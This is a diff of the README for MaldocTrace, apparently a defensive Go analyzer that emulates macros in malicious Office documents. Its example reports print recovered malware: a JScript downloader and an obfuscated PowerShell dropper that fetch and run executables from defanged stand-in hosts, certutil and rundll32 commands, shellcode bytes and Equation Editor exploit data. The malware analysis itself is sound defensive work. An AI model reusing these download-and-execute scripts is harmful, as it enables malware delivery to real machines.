@@ -1,6 +1,6 @@
 # MaldocTrace
 
-<p align="center"><img src="docs/demo.gif" alt="MaldocTrace following an IcedID OneNote dropper through three VBScript stages to the final rundll32 command" width="900"></p>
+<p align="center"><img src="docs/demo.gif" alt="MaldocTrace 0.7.0 analysing an Excel dropper encrypted with VelvetSweatshop: decryption, a remote OLE2Link object (CVE-2017-0199 pattern) and the embedded decoy workbook" width="900"></p>
 
 MaldocTrace is a defensive analyzer for malicious Office documents, written in Go. It extracts VBA and Excel 4.0 (XLM) macros, rebuilds obfuscated strings, and emulates the macros in a fully simulated environment. The output reports what the document *would* do: the commands it would run, the payloads it would decode and the files it would drop. All of it is backed by evidence that points to the module, procedure and line (or sheet and cell) that produced it.
 
@@ -11,7 +11,7 @@ Documents with no macros at all are covered too. Remote template injection, DDE 
 
 ## Features
 
-- **Container extraction**: OLE/CFB (`.doc`, `.xls`, `.ppt`, including the VBA project and OLE objects PowerPoint keeps in compressed `ExOleObjStg` records), OOXML (`.docx`, `.docm`, `.xlsx`, `.xlsm`, `.pptm`), RTF and raw VBA text. Includes MS-OVBA decompression, UserForm control properties, and resource limits against zip bombs and malformed containers.
+- **Container extraction**: OLE/CFB (`.doc`, `.xls`, `.ppt`, including the VBA project and OLE objects PowerPoint keeps in compressed `ExOleObjStg` records), OOXML (`.docx`, `.docm`, `.xlsx`, `.xlsm`, `.pptm`, with `altChunk` imports analysed as embedded files up to the input size limit), RTF and raw VBA text. Includes MS-OVBA decompression, UserForm control properties, and resource limits against zip bombs and malformed containers.
 - **Encrypted documents**: Excel's default password `VelvetSweatshop`, a short list of common passwords and any `--password` you give are tried against:
   - `.xls` workbooks encrypted with RC4 or RC4 CryptoAPI (`FILEPASS`), so cells and Excel 4.0 macro sheets can be read. The VBA project of an `.xls` is stored outside the encrypted stream and is always extracted;
   - OOXML files wrapped in `EncryptionInfo`/`EncryptedPackage` with ECMA-376 Standard (AES) or Agile (AES, SHA-1/256/384/512) encryption.
@@ -28,7 +28,7 @@ Documents with no macros at all are covered too. Remote template injection, DDE 
   - embedded `Shell.Explorer.1` browser objects (CVE-2026-21509) and the URL they open, with OLE objects identified by their storage CLSID even when `CompObj` is missing or forged;
   - DDE/DDEAUTO, `INCLUDEPICTURE`, `INCLUDETEXT` and `LINK` fields (including `QUOTE`-encoded ones) in `.docx`, RTF and every story of `.doc` files (body, headers, footnotes, comments, text boxes), and Excel DDE formulas and links;
   - embedded and linked OLE objects of `.doc` files (`ObjectPool`): class and ProgID, OLE Packages (label, original and temp path), URL and file monikers of linked objects (CVE-2017-0199 pattern) and Equation Editor exploits;
-  - RTF embedded objects decoded the way Word reads them (obfuscated `\objdata`, corrupted OLE1 headers), with Equation Editor exploit detection: the MTEF FONT overflow (CVE-2017-11882 / CVE-2018-0802) and the MATRIX overflow (CVE-2018-0798), plus extraction of the bytes that follow;
+  - RTF embedded objects decoded the way Word reads them (obfuscated `\objdata`, corrupted OLE1 headers), with Equation Editor exploit detection: the MTEF FONT overflow (CVE-2017-11882 / CVE-2018-0802) and the MATRIX overflow (CVE-2018-0798), plus extraction of the bytes that follow. Junk text that droppers hide in nested groups of `\objdata` (`{\panose ...}`) is skipped as Word does, and OLE Packages give up the file they carry, which is analysed on its own;
   - hyperlinks on pictures and cells, and QR-code lures;
   - embedded and linked OLE objects of `.xls` (`MBD` storages), `.doc` (`ObjectPool`) and OOXML (`embeddings/`) files: linked objects with URL monikers, OLE Packages, Equation Editor data, and the files they carry (PDF with its active-content markers and links, scripts, executables, archives). Embedded documents are analysed recursively and reported under `children` with their own verdict;
   - when nothing is found, the text report lists what was checked (also in the JSON `checks` field);
@@ -36,7 +36,8 @@ Documents with no macros at all are covered too. Remote template injection, DDE 
   - **Hidden modules**: a module in the VBA project (`dir` stream) that is missing from the `PROJECT` stream does not appear in the VBA editor but still runs (the EvilClippy technique); it is reported as `hidden_vba_module`.
 - **Payload hiding places**: cell values (`Sheets("x").Range("A1")`, `Cells(r, c)`), document properties (`BuiltInDocumentProperties("Comments")`, custom properties), document variables (`ActiveDocument.Variables`, from `.docx` settings and the `StwUser` table of `.doc` files) and UserForm controls (`TextBox.Text`, `Label.Caption`) are all available to the emulated macro.
 - **Document body text**: extracted from Word 97-2003 (piece table) and `.docx`. Droppers often hide their payload in the document body and read it back through `ActiveDocument.Paragraphs(n).Range.Text`.
-- **VBA interpreter**: a lexer, parser and bounded interpreter covering the subset of VBA that malware relies on: procedures, `ByRef` parameters, named arguments, conditional compilation, loops, arrays and the string built-ins.
+- **VBA interpreter**: a lexer, parser and bounded interpreter covering the subset of VBA that malware relies on: procedures, `ByRef` parameters, named arguments, conditional compilation, loops, arrays and the string built-ins. The default budget is 10 million steps, enough for script loaders that decode their next stage one character at a time.
+- **Self-modifying and self-replicating macros**: the VBE object model (`VBProject.VBComponents(...).CodeModule`: `Lines`, `InsertLines`, `ReplaceLine`, `DeleteLines`, `AddFromString`) is emulated over the module's real source and an empty `Normal.dotm`. A macro that decrypts its own body runs the decrypted code, the revealed lines are reported, and writing code into `Normal.dotm` is reported as `vba_self_replication`.
 - **Static deobfuscation**: constant folding of `Chr`/`StrReverse`/`Replace`/concatenation. Each value records how it was rebuilt (`concatenation+Chr`, `StrReverse`, ...).
 - **Simulated environment**:
   - processes: `WScript.Shell`, `Shell`, WMI `Win32_Process.Create` (both `GetObject` and `CreateObject("winmgmts:...")`)
@@ -47,7 +48,8 @@ Documents with no macros at all are covered too. Remote template injection, DDE 
   - Excel's object model (`Sheets`, `Worksheets`, `Range`, `Cells`, `Offset`), shared with the XLM engine, and `ExecuteExcel4Macro`/`Application.Run` into macro sheets
   - declared Windows APIs, with simulated `VarPtr` pointers
 - **Payload recovery**:
-  - PowerShell `-EncodedCommand` decoding, with static folding of `'ht'+'tp'` concatenations before URLs are extracted
+  - PowerShell `-EncodedCommand` decoding, also when PowerShell is started through `cmd /c` or `%ComSpec%`, with static folding of `'ht'+'tp'` concatenations before URLs are extracted
+  - Base64 literals decoded by `[Convert]::FromBase64String` inside a PowerShell command (for example C# loaders compiled in memory)
   - UTF-7 shellcode buffers passed to `MultiByteToWideChar(CP_UTF7)`
   - `certutil -decode`, reproduced over a virtual file system built from what the macro wrote
   - scripts passed to `ScriptControl.AddCode`, reported as script payloads rather than command lines
@@ -125,7 +127,7 @@ maldocTrace version
 | `--password PW` | Extra password to try on encrypted documents, before the built-in list (`VelvetSweatshop` and common passwords). Repeat it to try several. |
 | `--pcode` | Analyse every module from the VBA rebuilt from its compiled p-code instead of its source (stomped modules always are). The JSON report includes the rebuilt code as `pcode_source`. |
 | `--input-format vba` | Analyze a plain-text VBA file. |
-| `--timeout`, `--max-steps` | Per-file time budget and interpreter step budget. |
+| `--timeout`, `--max-steps` | Per-file time budget (default 2 minutes; emulation may use half of it) and interpreter step budget (default 10,000,000 steps, shared by all the VBA modules of a file). |
 
 ### Evasive Word formats
 
@@ -162,7 +164,7 @@ Every report starts with a **verdict** (`malicious`, `suspicious`, `clean` or `u
 
 ## Examples
 
-The four reports below come from real malicious documents and show the main recovery paths. Long blobs are shortened with `…`. The full values are in the JSON output.
+The five reports below come from real malicious documents, analysed with MaldocTrace 0.7.0, and show the main recovery paths. Long blobs are shortened with `…` (the full values are in the JSON output), and malicious hosts are replaced with reserved example names.
 
 ### 1. UTF-7 shellcode loader (`MultiByteToWideChar` → `EnumUILanguages`)
 
@@ -170,7 +172,12 @@ The macro fills a byte array with UTF-7 text and copies it into RWX memory with 
 
 ```
 $ maldocTrace analyze 394c97cc9d567e556a357f129aea03f737cbd2a1761df32146ef69d93afc73dc.doc
-MaldocTrace 0.1.0 (schema 1.2.0)
+Verdict: MALICIOUS (risk 100/100)
+  +60 1 command(s) the document runs were recovered (first: +VZCJSFXlgUiA7A-\x00+6AA-\x00\x00+SF3tg0gSTY1IL8LHA3I-\x00+EfYxgEgbwf//SHXKgfNvq…)
+  +60 1 decoded payload(s) are executable code
+  +25 macros present (1 auto-run entry point(s))
+  +5 1 network indicator(s)
+MaldocTrace 0.7.0 (schema 1.7.0)
 File: 394c97cc9d567e556a357f129aea03f737cbd2a1761df32146ef69d93afc73dc.doc (60418 bytes)
 SHA-256: 394c97cc9d567e556a357f129aea03f737cbd2a1761df32146ef69d93afc73dc
 Format: ooxml
@@ -179,7 +186,7 @@ Operational: completed | Semantic coverage: partial
 
 -- Recovered commands --
   [command-1] In-memory payload via MultiByteToWideChar
-      Command: +VZCJSFXlgUiA7A-\x00+6AA-\x00\x00+SF3tg0gSTY1IL8LHA3I-\x00+EfYxgEgbwf//SHXKgfNvqMHg5ITk5G+p/KRp…
+      Command: +VZCJSFXlgUiA7A-\x00+6AA-\x00\x00+SF3tg0gSTY1IL8LHA3I-\x00+EfYxgEgbwf//S…
       Receiver: kernel32.MultiByteToWideChar
       Source: ThisDocument.lllIiIjLliJjJIlJ:113 (inherited=false)
       Discovery: emulated_call
@@ -190,7 +197,10 @@ Operational: completed | Semantic coverage: partial
   [payload-1] UTF-7 buffer (ljLLJJLJjjjjJijI(0))
       Category: binary | 1858 bytes | sha256=063d85ce18b08987b75b57c5e01d1d7e8183b54d56c4473eca415285cb28a555
       Encoding: UTF-7 → UTF-16LE
-      Content (hex):
+      File type: shellcode
+        XOR decoder stub at offset 0x24 (key 0x1B)
+        single-byte XOR key 0xE4 reveals: hxxp://host7.example[.]invalid/agE7nqQLgssuVeUY/OGHAYZZFhfCtspqorBFNYMrx…
+      Content (hex, first 256 of 1858 bytes; full content in JSON decoded_payloads):
         90554889e5554881ec80000000e8000000005d4883ed12488d4d2f48c7c27203
         0000f61180311b48ffc148ffca75f381a86fe0c184e4e4e4a96fa4fca96984f4
         …
@@ -217,7 +227,13 @@ The macro reads command fragments from paragraphs 2, 4, 6 and 8 of the document.
 
 ```
 $ maldocTrace analyze 7dbd8ecfada1d39a81a58c9468b91039.doc
-MaldocTrace 0.1.0 (schema 1.2.0)
+Verdict: MALICIOUS (risk 100/100)
+  +70 2 command(s) the document runs were recovered (first: Certutil -decode C:\Users\Public\Ksh1.xls C:\Users\Public\Ksh1.pdf)
+  +60 1 decoded payload(s) are executable code
+  +30 2 file(s) written by the macro or embedded in the document
+  +25 macros present (2 auto-run entry point(s))
+  +5 1 network indicator(s)
+MaldocTrace 0.7.0 (schema 1.7.0)
 File: 7dbd8ecfada1d39a81a58c9468b91039.doc (850432 bytes)
 SHA-256: dc40e48d2eb0e57cd16b1792bdccc185440f632783c7bcc87c955e1d4e88fc95
 Format: cfb
@@ -246,15 +262,28 @@ Operational: completed | Semantic coverage: supported_subset
       Encoding: Base64 (certutil -decode)
       File type: PE32 DLL
         machine=0x014c
+        subsystem=console
+        entry_point=0x7d64
         compiled=2020-10-28T04:01:47Z
-        sections=.text,.rdata,.data,.rsrc,.reloc
+        sections=.text(70656 bytes, entropy 5.79), .rdata(24064 bytes, entropy 4.93), .data(2048 bytes, entropy 2.47), .rsrc(345088 bytes, entropy 7.97 packed?), .reloc(4096 bytes, entropy 6.25)
+        imported_functions=76
+        notable_imports[anti-analysis]=IsDebuggerPresent
+        notable_imports[loader]=GetProcAddress
+        notable_imports[network]=InternetOpenA,InternetOpenUrlA,InternetReadFile
+        notable_imports[process]=CreateProcessA
       Note: input C:\Users\Public\Ksh1.xls written by event-3
       Note: loaded by command-2: Rundll32 C:\Users\Public\Ksh1.pdf,In
       Content (hex, first 256 of 446976 bytes; full content in JSON decoded_payloads):
         4d5a90000300000004000000ffff0000b8000000000000004000000000000000
+        0000000000000000000000000000000000000000000000000000000008010000
         …
       Derived from: command-1
       Status: decoded
+
+-- Storage timestamps (UTC) --
+  Root Entry                           created -                    modified 2020-10-28T04:44:08Z
+  Macros                               created 2020-10-28T04:44:08Z modified 2020-10-28T04:44:08Z
+  Macros/VBA                           created 2020-10-28T04:44:08Z modified 2020-10-28T04:44:08Z
 
 -- Entry points --
   ThisDocument.Document_Close  (Document_Close event)
@@ -272,7 +301,7 @@ Operational: completed | Semantic coverage: supported_subset
   #6 api_call [ThisDocument.Form_Close:29] 6000
   #7 wmi_process_create [ThisDocument.SetTask:41] → command-2
 
--- Reconstructed artifacts --
+-- Reconstructed and embedded files --
   C:\Users\Public\Ksh1.xls sha256=9de083f693c144a38d697089f6560a2efe81b1ad1c5385ec07d6b41bb54b8ffe (595972 bytes)
   C:\Users\Public\Ksh1.doc sha256=9de083f693c144a38d697089f6560a2efe81b1ad1c5385ec07d6b41bb54b8ffe (595972 bytes)
 
@@ -287,7 +316,11 @@ The macro creates a `ScriptControl`, sets its language to JScript, adds a downlo
 
 ```
 $ maldocTrace analyze 9eebae3cce1e63f01eaa6867ae8537cf19162527bb7e7d752282f0e20dc03a66.bin
-MaldocTrace 0.1.0 (schema 1.2.0)
+Verdict: MALICIOUS (risk 60/100)
+  +25 1 encoded payload(s) or script(s) decoded
+  +25 macros present (1 auto-run entry point(s))
+  +10 2 network indicator(s)
+MaldocTrace 0.7.0 (schema 1.7.0)
 File: 9eebae3cce1e63f01eaa6867ae8537cf19162527bb7e7d752282f0e20dc03a66.bin (178819 bytes)
 SHA-256: 9eebae3cce1e63f01eaa6867ae8537cf19162527bb7e7d752282f0e20dc03a66
 Format: ooxml
@@ -299,7 +332,7 @@ Operational: completed | Semantic coverage: supported_subset
       Category: script | Language: JScript | 555 bytes | sha256=cbf2ae49467472c81c8d7dc3492cae31073050a6ab41414a12a0e82c9f6ff7fa
       Defines: hexer
       Content:
-        function hexer () { var shell = new ActiveXObject ("WScript.Shell");var fso = new ActiveXObject ("Scripting.FileSystemObject");var tmp_path = fso.GetSpecialFolder( 2) + "\\\\" + fso.GetTempName();var stream = new ActiveXObject ("ADODB.Stream");stream.Open();stream.Type = 1;stream.Position = 0; var ass = new ActiveXObject("Microsoft.XMLHTTP");ass.open("GET", "hxxp://host1.example[.]invalid/load5.exe", 0);ass.send();stream.Write(ass.ResponseBody);stream.SaveToFile(tmp_path);stream.Close();var cmdrun = "cmd.exe /c " + tmp_path; shell.run(cmdrun, 0); }
+        function hexer () { var shell = new ActiveXObject ("WScript.Shell");var fso = new ActiveXObject ("Scripting.FileSystemObject");var tmp_path = fso.GetSpecialFolder( 2) + "\\\\" + fso.GetTempName();var stream = new ActiveXObject ("ADODB.Stream");stream.Open();stream.Type = 1;stream.Position = 0; var ass = new ActiveXObject("Microsoft.XMLHTTP");ass.open("GET", "hxxp://host1.example[.]invalid/load5.exe", 0);ass.send();stream.Write(ass.ResponseBody);stream.SaveToFile(tmp_path)… cmdrun = "cmd.exe /c " + tmp_path; shell.run(cmdrun, 0); }
       Derived from: event-2
       Status: recovered
 
@@ -330,7 +363,12 @@ The macro starts PowerShell through `winmgmts:Win32_Process.Create`. MaldocTrace
 
 ```
 $ maldocTrace analyze PO-465514-180820.doc.bin
-MaldocTrace 0.1.0 (schema 1.2.0)
+Verdict: MALICIOUS (risk 100/100)
+  +60 1 command(s) the document runs were recovered (first: powersheLL -e JABPAGcAbwB1AF8ANQAxAD0AKAAnAFEAdAA3ACcAKwAnADEAJwArACcAdABsADUAJw…)
+  +25 1 encoded payload(s) or script(s) decoded
+  +25 macros present (1 auto-run entry point(s))
+  +20 11 network indicator(s)
+MaldocTrace 0.7.0 (schema 1.7.0)
 File: PO-465514-180820.doc.bin (178840 bytes)
 SHA-256: 044aa7e93ec81b297b53aaebad9bbac1a9d754219b001aaf5d4261665af30bc7
 Format: cfb
@@ -339,7 +377,7 @@ Operational: completed | Semantic coverage: partial
 
 -- Recovered commands --
   [command-1] PowerShell
-      Command: powersheLL -e JABPAGcAbwB1AF8ANQAxAD0AKAAnAFEAdAA3ACcAKwAnADEAJwArACcAdABsADUAJwApADsALgAoACcAbgBlACcAKwAnAHcALQBp…
+      Command: powersheLL -e JABPAGcAbwB1AF8ANQAxAD0AKAAnAFEAdAA3ACcAKwAnADEAJwArACcAdABsADUAJwApADsA…
       Receiver: Win32_Process.Create
       Source: Qh300jh2fz8xvw.Hbpixwncmtfs0n:120 (inherited=true)
       Discovery: emulated_call
@@ -351,9 +389,18 @@ Operational: completed | Semantic coverage: partial
       Category: encoded_command | Language: PowerShell | 2514 bytes | sha256=5d577b5d9853ff67f14930be4c6c1069c498760cb0276d986d95f8d300773632
       Encoding: Base64 → UTF-16LE
       Content (normalized: powershell_string_concatenation; raw in JSON):
-        $Ogou_51=('Qt71tl5');.('new-item') $ENV:tEmp\OFFICE2019 -itemtype DiREctorY;[Net.ServicePointManager]::"S`eCUriTy`PrOT`OC`Ol" = ('tls12, tls11, tls');$Qakfo0q = ('Z0fv3kbg');$Brv35rs=('E6h4nkn');$Ec9w4e0=$env:temp+(('N3pOffice2019N3p')."re`Pl`AcE"('N3p',[sTriNg][CHaR]92))+$Qakfo0q+('.exe');$Z_jji3m=('Ogp57wj');$Y7jmxz8=&('new-object') NET.webcLIEnt;$Innewc_=('hxxp://host2.example[.]invalid/a/*hxxp://host3.example[.]invalid/b/*hxxps://host4.example[.]invalid/c/*hxxp://host5.example[.]invalid/d/*hxxp://host6.example[.]invalid/e/')."sP`lIt"([char]42);$Fe8neg4=('Kymrw9w');foreach($Msuonh8 in $Innewc_){try{$Y7jmxz8."DoW`NLoAd`Fi`LE"($Msuonh8, $Ec9w4e0);$Ui3l49g=('Dohxbzg');If ((&('Get-Item') $Ec9w4e0)."lEng`Th" -ge 31451) {&('Invoke-Item')($Ec9w4e0);$Cwio_h5=('E6vp7vw');break;$Tay50lk=('Ph10gb1')}}catch{}}$U7tmnk4=('Yewcw8k')
+        $Ogou_51=('Qt71tl5');.('new-item') $ENV:tEmp\OFFICE2019 -itemtype DiREctorY;[Net.ServicePointManager]::"S`eCUriTy`PrOT`OC`Ol" = ('tls12, tls11, tls');$Qakfo0q = ('Z0fv3kbg');$Brv35rs=('E6h4nkn');$Ec9w4e0=$env:temp+(('N3pOffice2019N3p… NET.webcLIEnt;$Innewc_=('hxxp://host2.example[.]invalid/a/*hxxp://host3.… in $Innewc_){try{$Y7jmxz8."DoW`NLoAd`Fi`LE"($Msuonh8, $Ec9w4e0);$Ui3l49g=('Dohxbzg');If ((&('Get-Item') $Ec9w4e0)."lEng`Th" -ge 31451) {&('Invoke-Item')($Ec9w4e0);$Cwio_h5=('E6vp7vw');break;$Tay50lk=('Ph10gb…
       Derived from: command-1
       Status: decoded
+
+-- Storage timestamps (UTC) --
+  Root Entry                           created -                    modified 2020-08-18T08:20:01Z
+  Macros                               created 2020-08-18T08:19:54Z modified 2020-08-18T08:19:54Z
+  Macros/VBA                           created 2020-08-18T08:19:54Z modified 2020-08-18T08:19:54Z
+  Macros/Qh300jh2fz8xvw                created 2020-08-18T08:19:54Z modified 2020-08-18T08:19:54Z
+  Macros/Qh300jh2fz8xvw/i05            created 2020-08-18T08:19:54Z modified 2020-08-18T08:19:54Z
+  Macros/Qh300jh2fz8xvw/i07            created 2020-08-18T08:19:54Z modified 2020-08-18T08:19:54Z
+  Macros/Qh300jh2fz8xvw/i08            created 2020-08-18T08:19:54Z modified 2020-08-18T08:19:54Z
 
 -- Entry points --
   G6srlicitafymaaqhy.Document_open  (Document_Open event)
@@ -375,7 +422,13 @@ Reconstructed strings: 98 (hidden; use --show-strings, or see decoded_strings in
 The RTF hides an `Equation.3` object behind junk control-word parameters, ignorable groups and a corrupted OLE1 header. MaldocTrace decodes `\objdata` the way Word does. It then finds the oversized MTEF `MATRIX` record and extracts the bytes that follow it, which are the first-stage shellcode.
 
 ```
-MaldocTrace 0.2.0 (schema 1.3.0)
+$ maldocTrace analyze "Project No.88719_ECOFIX.rtf.bin"
+Verdict: MALICIOUS (risk 100/100)
+  +15 medium static finding: ole_link
+  +15 medium static finding: ole_autoupdate
+  +40 high static finding: embedded_ole
+  +60 high static finding: equation_editor_exploit
+MaldocTrace 0.7.0 (schema 1.7.0)
 File: Project No.88719_ECOFIX.rtf.bin (123376 bytes)
 SHA-256: 4488de9b8c97006d9784b08dd4d8d41de2473253dd4d58e93e8b2a68eb6a97db
 Format: rtf
@@ -394,7 +447,7 @@ Operational: completed | Semantic coverage: supported_subset
       Location: rtf \objdata at offset 14584
       Detail: embedded OLE object of class EquATioN.3 (1414 bytes); Equation Editor object (EQNEDT32.EXE, a frequent exploit target); MTEF MATRIX record declares 236 rows x 30 columns, overflowing Equation Editor's partition buffer (CVE-2018-0798)
   [finding-4] equation_editor_exploit (high)
-      Target: 0000…29c34400000000e844000000eb42eb60e99a000000e99d0000009c515681e9067e0000… [truncated display: 2048 bytes; full value in JSON static_findings]
+      Target: 000000000000000000000000000000000000000000000000500645000000000000000000… [truncated display: 2048 bytes; full value in JSON static_findings]
       Location: rtf \objdata at offset 14584
       Detail: MTEF MATRIX record declares 236 rows x 30 columns, overflowing Equation Editor's partition buffer (CVE-2018-0798); target is the bytes after the malformed record (hex; usually the first-stage shellcode)
 ```
@@ -466,7 +519,9 @@ Regression tests that use real samples look for them in `samples/` and are skipp
 go test -run '^$' -fuzz '^FuzzAnalyzeVBA$' -fuzztime 60s .
 go test -run '^$' -fuzz '^FuzzAnalyzeBytes$' -fuzztime 60s .
 go test -run '^$' -fuzz '^FuzzParseXLM$' -fuzztime 60s ./emulation
+go test -run '^$' -fuzz '^FuzzAnalyzeVBScript$' -fuzztime 60s .   # also FuzzOneNote, FuzzEmail
 go test -run '^$' -fuzz '^FuzzBIFF$' -fuzztime 60s ./extractor   # also FuzzDecompile, FuzzRTF
+go test -run '^$' -fuzz '^FuzzDeobfuscateBatch$' -fuzztime 60s ./payload
 ```
 
 Inputs that made the fuzzers fail are kept under `testdata/fuzz/` as permanent regression cases.
